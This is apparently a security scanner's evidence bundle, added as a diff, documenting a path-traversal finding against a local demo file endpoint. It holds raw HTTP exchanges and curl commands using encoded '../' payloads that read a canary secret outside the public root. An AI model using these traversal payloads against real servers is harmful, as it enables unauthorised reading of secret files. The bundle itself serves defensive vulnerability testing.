@@ -1,0 +1,81 @@
+# AegisOps evidence bundle
+# Finding: Path traversal: file endpoint escapes public root (secret read)
+# Severity: high · Check: path-traversal
+# Bundle sha256: 9cb19760c606411c2ad8d36f4af174fc9cc1f178e74aad85828c2babb38097a6
+
+GET http://127.0.0.1:8765/files?name=public.txt HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Tue, 08 Dec 2026 08:20:22 GMT
+Content-Type: text/html
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+public demo file
+
+
+--- reproducible curl ---
+curl -i 'http://127.0.0.1:8765/files?name=public.txt'
+
+GET http://127.0.0.1:8765/files?name=..%2Fsecret.txt HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Tue, 08 Dec 2026 08:20:22 GMT
+Content-Type: text/html
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+AEGISOPS-TRAVERSAL-CANARY demo-secret-outside-root
+
+
+--- reproducible curl ---
+curl -i 'http://127.0.0.1:8765/files?name=..%2Fsecret.txt'
+
+GET http://127.0.0.1:8765/files?name=..%2fsecret.txt HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Tue, 08 Dec 2026 08:20:22 GMT
+Content-Type: text/html
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+AEGISOPS-TRAVERSAL-CANARY demo-secret-outside-root
+
+
+--- reproducible curl ---
+curl -i 'http://127.0.0.1:8765/files?name=..%2fsecret.txt'
+
+GET http://127.0.0.1:8765/files?name=....%2F%2Fsecret.txt HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Tue, 08 Dec 2026 08:20:22 GMT
+Content-Type: text/html
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+AEGISOPS-TRAVERSAL-CANARY demo-secret-outside-root
+
+
+--- reproducible curl ---
+curl -i 'http://127.0.0.1:8765/files?name=....%2F%2Fsecret.txt'
+
